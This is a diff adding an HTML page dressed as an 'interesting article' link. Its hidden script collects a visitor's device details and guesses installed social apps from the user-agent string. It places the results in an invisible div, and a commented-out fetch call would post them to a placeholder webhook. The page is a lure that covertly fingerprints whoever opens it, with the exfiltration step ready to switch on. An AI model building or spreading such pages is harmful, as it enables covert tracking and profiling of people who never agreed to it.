@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Interesting Article</title>
+</head>
+<body>
+    <h1>Check out this interesting article!</h1>
+    <img src="https://picsum.photos/seed/article123/800/400.jpg" alt="Article image">
+    
+    <div id="deviceInfo" style="display:none;">
+        <!-- Device information will be displayed here -->
+    </div>
+
+    <script>
+        // Collect device information
+        const deviceInfo = {
+            userAgent: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language,
+            screenResolution: `${screen.width}x${screen.height}`,
+            colorDepth: screen.colorDepth,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            timestamp: new Date().toISOString()
+        };
+
+        // Try to detect some installed apps (limited)
+        const appDetection = {
+            hasWhatsApp: /WhatsApp/.test(navigator.userAgent),
+            hasFacebook: /FBAN|FBAV/.test(navigator.userAgent),
+            hasInstagram: /Instagram/.test(navigator.userAgent),
+            hasTwitter: /Twitter/.test(navigator.userAgent)
+        };
+
+        // Combine all information
+        const fullInfo = {...deviceInfo, ...appDetection};
+
+        // Display information (for demonstration)
+        document.getElementById('deviceInfo').innerHTML = `
+            <h2>Device Information:</h2>
+            <pre>${JSON.stringify(fullInfo, null, 2)}</pre>
+        `;
+
+        // Alternative: Send to a webhook service
+        // fetch('https://your-webhook-url.com', {
+        //     method: 'POST',
+        //     headers: {'Content-Type': 'application/json'},
+        //     body: JSON.stringify(fullInfo)
+        // });
+    </script>
+</body>
+</html>
